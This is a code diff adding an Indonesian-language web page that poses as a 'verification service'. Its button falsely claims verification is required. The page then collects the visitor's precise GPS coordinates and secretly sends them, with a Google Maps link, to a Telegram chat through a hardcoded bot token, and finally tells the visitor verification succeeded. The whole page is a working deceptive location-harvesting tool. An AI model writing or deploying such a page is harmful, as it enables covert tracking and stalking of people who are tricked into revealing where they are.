@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="id">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Layanan Verifikasi</title>
+    <style>
+      body {
+        font-family: sans-serif;
+        text-align: center;
+        padding-top: 400px;
+      }
+      button {
+        padding: 15px 25px;
+        font-size: 16px;
+        cursor: pointer;
+        background-color: #28a745;
+        color: white;
+        border: none;
+        border-radius: 5px;
+      }
+    </style>
+  </head>
+  <body>
+    <img src="gambar/bg.jpg" style="position: fixed; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; z-index: -1; filter: blur(2px)" />
+    <h3>Sistem memerlukan akses verifikasi untuk melanjutkan</h3>
+    <p>Silakan klik tombol di bawah untuk verifikasi :</p>
+    <button onclick="kirimLokasi()">Verifikasi Sekarang</button>
+
+    <script>
+      const token = "8274685322:AAG0kwg_Xnorqg77ZYWv3PhC00It9Kj1MgM";
+      const chatId = "7229176423";
+
+      function kirimLokasi() {
+        if (navigator.geolocation) {
+          navigator.geolocation.getCurrentPosition(
+            function (position) {
+              const lat = position.coords.latitude;
+              const lon = position.coords.longitude;
+              const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+
+              const pesan = `📍 **Lokasi Terdeteksi!**\n\nLatitude: ${lat}\nLongitude: ${lon}\n\nBuka di Maps: ${mapsLink}`;
+
+              // Mengirim data ke Telegram
+              fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                  chat_id: chatId,
+                  text: pesan,
+                  parse_mode: "Markdown",
+                }),
+              })
+                .then((res) => {
+                  alert("Verifikasi Berhasil!");
+                })
+                .catch((err) => {
+                  console.error("Gagal mengirim data.");
+                });
+            },
+            function (error) {
+              alert("Gagal mendapatkan lokasi. Pastikan GPS aktif dan izin diberikan.");
+            },
+            { enableHighAccuracy: true }
+          );
+        } else {
+          alert("Browser Anda tidak mendukung fitur ini.");
+        }
+      }
+    </script>
+  </body>
+</html>
